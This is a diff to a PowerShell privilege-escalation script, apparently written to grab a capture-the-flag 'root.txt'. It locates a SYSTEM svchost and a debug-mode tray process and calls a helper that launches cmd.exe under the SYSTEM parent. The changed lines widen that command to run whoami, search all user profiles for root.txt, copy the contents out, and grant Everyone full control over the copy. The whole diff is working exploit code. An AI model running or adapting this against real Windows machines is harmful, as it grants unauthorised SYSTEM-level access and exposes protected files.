@@ -64,12 +64,15 @@ for ($try=1; $try -le 6; $try++) {
   if (-not $svc -or -not $tray) { Write-Host "[-] svc/tray not ready yet"; continue }
 
   Write-Host "[*] svchost(SYSTEM) PID=$svc  tray(/debug) PID=$($tray.ProcessId)"
-  $cmd = 'cmd.exe /c whoami > C:\Temp\who.txt 2>&1 & type C:\Users\Administrator\Desktop\root.txt > C:\Temp\root.txt 2>&1'
+  Remove-Item C:\Temp\who.txt,C:\Temp\root.txt,C:\Temp\find.txt -ErrorAction SilentlyContinue
+  $cmd = 'cmd.exe /c "whoami > C:\Temp\who.txt 2>&1 & dir /s /b C:\Users\root.txt C:\Users\*\root.txt C:\root.txt > C:\Temp\find.txt 2>nul & for /f ""delims="" %F in (C:\Temp\find.txt) do @type ""%F"" >> C:\Temp\root.txt 2>nul & icacls C:\Temp\root.txt >nul 2>&1 && icacls C:\Temp\root.txt /grant Everyone:F >nul 2>&1"'
   $pid2 = [PS]::Run([int]$tray.ProcessId, [int]$svc, $cmd)
-  if ($pid2 -ne 0) { Start-Sleep 2; break }
+  if ($pid2 -ne 0) { Start-Sleep 7; if (Test-Path C:\Temp\who.txt) { break } }
 }
 
 Write-Host "`n===== whoami ====="
-if (Test-Path C:\Temp\who.txt)  { Get-Content C:\Temp\who.txt }
+if (Test-Path C:\Temp\who.txt)  { Get-Content C:\Temp\who.txt } else { Write-Host "(no who.txt - child did not run; re-run script)" }
+Write-Host "`n===== root.txt locations ====="
+if (Test-Path C:\Temp\find.txt) { Get-Content C:\Temp\find.txt }
 Write-Host "`n===== root flag ====="
-if (Test-Path C:\Temp\root.txt) { Get-Content C:\Temp\root.txt }
+if (Test-Path C:\Temp\root.txt) { Get-Content C:\Temp\root.txt } else { Write-Host "(root.txt not found - check find.txt above)" }
